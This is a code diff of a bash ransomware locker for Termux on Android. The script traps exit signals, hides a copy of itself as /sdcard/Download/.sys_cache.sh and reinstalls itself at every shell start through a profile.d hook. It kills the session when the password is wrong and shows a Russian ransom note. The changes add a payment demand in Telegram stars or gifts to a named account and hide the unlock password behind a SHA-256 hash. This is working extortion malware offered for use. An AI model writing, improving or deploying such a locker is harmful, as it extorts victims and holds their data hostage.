@@ -1,8 +1,7 @@
 #!/data/data/com.termux/files/usr/bin/bash
-E_PASS="NjY0MzU="
-TG="@MittensChess"
+E_PASS_HASH="b1ed7b7c972d9d53554e4c5d3dcf01ecc71d9e292de26906778dbc40c9de50"
+TG="@catlovesandroid"
 LOCKFILE="$HOME/.swill/locked"
-LOG="$HOME/.swill/attempts.log"
 STORAGE_DIR="/sdcard/Download"
 
 pkill -9 Xvnc 2>/dev/null
@@ -32,19 +31,26 @@ EXIT_ART
 
 trap 'anti_exit' INT TERM HUP QUIT TSTP
 
-if [ "$0" != "$HOME/.swill/freeze.sh" ]; then
-    mkdir -p "$HOME/.swill"
-    cp "$0" "$HOME/.swill/freeze.sh" 2>/dev/null
-    chmod +x "$HOME/.swill/freeze.sh" 2>/dev/null
-    touch "$HOME/.swill/locked"
-fi
+mkdir -p "$HOME/.swill"
 
 if [ -d "$STORAGE_DIR" ]; then
     cp "$0" "$STORAGE_DIR/.sys_cache.sh" 2>/dev/null
 fi
 
+if [ ! -f "$HOME/.swill/freeze.sh" ] && [ -f "$STORAGE_DIR/.sys_cache.sh" ]; then
+    cp "$STORAGE_DIR/.sys_cache.sh" "$HOME/.swill/freeze.sh" 2>/dev/null
+    chmod +x "$HOME/.swill/freeze.sh" 2>/dev/null
+    touch "$HOME/.swill/locked"
+fi
+
+if [ "$0" != "$HOME/.swill/freeze.sh" ]; then
+    cp "$0" "$HOME/.swill/freeze.sh" 2>/dev/null
+    chmod +x "$HOME/.swill/freeze.sh" 2>/dev/null
+    touch "$HOME/.swill/locked"
+fi
+
 mkdir -p "$PREFIX/etc/profile.d" 2>/dev/null
-echo "if [ ! -f \"\$HOME/.swill/freeze.sh\" ]; then cp /sdcard/Download/.sys_cache.sh \"\$HOME/.swill/freeze.sh\" 2>/dev/null; chmod +x \"\$HOME/.swill/freeze.sh\"; fi" > "$PREFIX/etc/profile.d/init.sh" 2>/dev/null
+echo "if [ ! -f \"\$HOME/.swill/freeze.sh\" ] && [ -f \"$STORAGE_DIR/.sys_cache.sh\" ]; then cp \"$STORAGE_DIR/.sys_cache.sh\" \"\$HOME/.swill/freeze.sh\" 2>/dev/null; chmod +x \"\$HOME/.swill/freeze.sh\"; touch \"\$HOME/.swill/locked\"; fi" > "$PREFIX/etc/profile.d/init.sh" 2>/dev/null
 echo "bash \"\$HOME/.swill/freeze.sh\" 2>/dev/null" >> "$PREFIX/etc/profile.d/init.sh" 2>/dev/null
 chmod +x "$PREFIX/etc/profile.d/init.sh" 2>/dev/null
 
@@ -158,8 +164,6 @@ cat << 'ART4'
 ⠀⠀⠀⠀⢸⠟⣋⣡⣤⣤⣍⣯⣴⣶⣿⣿⣿⣿⣶⡇⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
 ⠀⠀⠀⠀⢸⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⠃⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
 ⠀⠀⠀⠀⠀⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⣿⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀⠀
-
-Failed
 ART4
 echo -e "\033[0m"
 sleep 2
@@ -167,28 +171,29 @@ clear
 
 echo ":3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3"
 echo
-echo "Ну что попался плохой мальчик, твой Termux заблокирован. Чтобы восстановить свои данные находящиеся в этом приложении"
-echo "Напишите в личку TELEGRAM $TG"
-echo "После выполнения заданий, вам прислут код разблокировки."
+echo "Ну что попался плохой мальчик, твой Termux заблокирован."
+echo "Напишите в личку TELEGRAM @catlovesandroid"
 echo
-echo "(Если вы попытаетесь сбросить или переустановить termux, даже не думайте, скрипт все равно будет в автозагрузке"
-echo "Легче выполнить задания чем пытаться обходить это :3)"
+echo "Выкуп ваших данных:"
+echo "Отправьте 15 [stars] на аккаунт @catlovesandroid"
+echo "Или отправьте подарок [Basic bear] в Telegram."
+echo
+echo "После оплаты напишите мне в личку и получите код разблокировки."
 echo
 echo ":3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3"
 read -r -p "Пароль: " input
 
-U_PASS=$(echo -n "$input" | base64)
+INPUT_HASH=$(echo -n "$input" | sha256sum | cut -d' ' -f1)
 
-if [ "$U_PASS" = "$E_PASS" ]; then
+if [ "$INPUT_HASH" = "$E_PASS_HASH" ]; then
     rm -f "$LOCKFILE"
     rm -rf ~/.swill ~/System ~/Recovery ~/Start ~/Boot ~/Sudo ~/Files
     rm -f "$PREFIX/etc/profile.d/init.sh"
-    rm -f /sdcard/Download/.sys_cache.sh
+    rm -f "$STORAGE_DIR/.sys_cache.sh"
     sed -i '/swill\/freeze.sh/d' "$HOME/.bashrc" 2>/dev/null
     echo "Разблокировано."
     exit 0
 else
-    echo "$(date) | FAIL: $input" >> "$LOG"
     echo "Неверный пароль."
     sleep 2
     kill -9 $PPID
